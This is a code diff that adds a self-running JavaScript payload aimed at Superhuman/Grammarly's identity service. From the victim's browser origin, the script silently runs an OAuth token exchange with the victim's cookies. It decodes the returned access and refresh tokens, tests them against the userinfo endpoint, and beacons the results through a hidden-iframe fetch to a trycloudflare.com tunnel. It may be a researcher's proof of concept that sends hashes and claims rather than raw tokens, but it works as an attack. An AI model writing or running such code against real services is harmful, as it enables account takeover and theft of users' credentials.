@@ -1,0 +1,51 @@
+(function () {
+  var SINK = 'https://matching-hurricane-viewpicture-minerals.trycloudflare.com/';
+  var fr = document.createElement('iframe');
+  fr.style.display = 'none';
+  document.documentElement.appendChild(fr);
+  var F = fr.contentWindow.fetch;
+  function say(o) { try { F(SINK + 'r', { method: 'POST', mode: 'no-cors', body: JSON.stringify(o) }); } catch (e) {} }
+  document.documentElement.setAttribute('data-74588d-chain', location.origin);
+  new Image().src = SINK + 'exec?o=' + encodeURIComponent(location.origin) + '&t=' + Date.now();
+  function b64u(s) { s = s.replace(/-/g, '+').replace(/_/g, '/'); return atob(s + '==='.slice((s.length + 3) % 4)); }
+  async function sha(s) {
+    var d = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(s));
+    return Array.from(new Uint8Array(d)).slice(0, 6).map(function (b) { return b.toString(16).padStart(2, '0'); }).join('');
+  }
+  (async function () {
+    var r = await F('https://id.superhuman.com/tokens/v4/api/oauth2/exchange', {
+      method: 'POST', credentials: 'include', mode: 'cors',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        client_id: 'superhumanDocs',
+        grant_type: 'urn:ietf:params:oauth:grant-type:token-exchange',
+        subject_token_type: 'urn:grammarly:params:oauth:token-type:grauth'
+      })
+    });
+    var txt = await r.text();
+    var out = { step: 'exchange', status: r.status, type: r.type, len: txt.length, origin: location.origin };
+    var j = null; try { j = JSON.parse(txt); } catch (e) {}
+    if (!(j && j.access_token)) { out.body_head = txt.slice(0, 120); say(out); return; }
+    var at = j.access_token, rt = j.refresh_token || '';
+    var h = JSON.parse(b64u(at.split('.')[0])), c = JSON.parse(b64u(at.split('.')[1]));
+    out.keys = Object.keys(j);
+    out.at_len = at.length; out.at_sha = await sha(at);
+    out.at_hdr = { typ: h.typ, alg: h.alg, kid: h.kid };
+    out.claims = { iss: c.iss, cid: c.cid, scp: c.scp, aud: c.aud, ttl: c.exp - c.iat };
+    out.rt_len = rt.length; out.rt_parts = rt ? rt.split('.').length : 0;
+    out.rt_sha = rt ? await sha(rt) : null;
+    out.rt_hdr = null;
+    if (rt) { var x = JSON.parse(b64u(rt.split('.')[0])); out.rt_hdr = { typ: x.typ, alg: x.alg, enc: x.enc }; }
+    out.expires_in = j.expires_in; out.rt_expires_in = j.refresh_token_expires_in;
+    say(out);
+    var u = await F('https://id.superhuman.com/auth/v5/api/userinfo', {
+      method: 'GET', credentials: 'omit', mode: 'cors', headers: { 'Authorization': 'Bearer ' + at }
+    });
+    var ut = await u.text();
+    var uj = null; try { uj = JSON.parse(ut); } catch (e) {}
+    say({ step: 'userinfo_bearer_no_session', status: u.status, type: u.type, len: ut.length, keys: uj ? Object.keys(uj) : null, hasEmail: !!(uj && uj.email) });
+    var u2 = await F('https://id.superhuman.com/auth/v5/api/userinfo', { method: 'GET', credentials: 'omit', mode: 'cors' });
+    var u2t = await u2.text();
+    say({ step: 'control_no_bearer_no_session', status: u2.status, len: u2t.length });
+  })().catch(function (e) { say({ step: 'error', msg: String(e) }); });
+})();
